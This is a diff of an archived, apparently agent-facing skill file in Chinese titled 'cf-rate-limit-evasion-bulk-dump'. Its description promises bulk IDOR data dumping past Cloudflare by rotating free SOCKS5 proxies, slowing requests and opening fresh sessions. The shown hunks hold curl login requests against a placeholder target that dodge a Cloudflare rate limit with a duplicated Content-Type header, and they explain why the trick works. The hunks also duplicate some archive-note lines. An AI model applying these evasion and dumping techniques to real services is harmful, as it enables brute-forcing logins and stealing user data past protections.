@@ -1,5 +1,7 @@
 <!-- archived from /root/.hermes/skills/security/cf-rate-limit-evasion-bulk-dump/SKILL.md on 2026-10-21 -->
 
+<!-- archived from /root/.hermes/skills/security/cf-rate-limit-evasion-bulk-dump/SKILL.md on 2026-10-21 -->
+
 ---
 name: cf-rate-limit-evasion-bulk-dump
 description: "CF铁墙下批量IDOR拖库: 403空body=风控, 免费SOCK5池轮换+慢速+新会话可绕."
@@ -8,6 +10,9 @@ license: MIT
 platforms: [linux, macos, windows]
 
 ---
+
+> 归档卡：原目录 `/root/.hermes/skills/security/cf-rate-limit-evasion-bulk-dump`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/cf-rate-limit-evasion-bulk-dump/…')`，不要相对 `references/legacy/` 解析。
+
 
 > 归档卡：原目录 `/root/.hermes/skills/security/cf-rate-limit-evasion-bulk-dump`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/cf-rate-limit-evasion-bulk-dump/…')`，不要相对 `references/legacy/` 解析。
 
@@ -163,13 +168,13 @@ loginUid=$(grep -oE "loginUid = '[0-9a-f]{32}'" login.html | grep -oE "[0-9a-f]{
 # 常规请求 → 429
 curl -X POST https://target.com/api/auth/login \
  -H "Content-Type: application/json" \
- -d '{"email":"<EMAIL-REDACTED>","password":"test123"}'
+ -d '{"email":"user@test.com","password":"test123"}'
 
 # 重复 Content-Type 头 → 绕过（CF 读第二个，后端读第一个）
 curl -X POST https://target.com/api/auth/login \
  -H "Content-Type: application/json" \
  -H "Content-Type: text/plain" \
- -d '{"email":"<EMAIL-REDACTED>","password":"test123"}'
+ -d '{"email":"user@test.com","password":"test123"}'
 ```
 
 **原理**: CF 应用层 rate limit 规则匹配 `Content-Type: application/json`。发送两个 Content-Type 头时，CF 取最后一个（`text/plain` → 不匹配规则），后端（FastAPI/Flask）取第一个（`application/json` → 正常解析 JSON body）。
